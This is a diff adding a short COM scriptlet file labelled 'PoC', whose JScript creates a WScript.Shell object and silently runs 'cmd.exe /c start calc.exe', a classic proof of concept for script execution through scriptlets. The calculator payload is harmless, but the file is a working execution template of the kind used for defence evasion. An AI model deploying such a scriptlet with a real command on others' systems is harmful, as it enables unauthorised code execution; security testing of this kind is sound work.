@@ -1,0 +1,11 @@
+<?XML version="1.0"?>
+<scriptlet>
+  	<registration progid="PoC" classid="{AAAAAAAA-BBBB-CCCC-DDDD-EEEEEEEEEEEE}">
+		<script language="JScript">
+			<![CDATA[
+				var shell = new ActiveXObject("WScript.Shell");
+				shell.Run("cmd.exe /c start calc.exe", 0, false);
+			]]>
+		</script>
+  	</registration>
+</scriptlet>
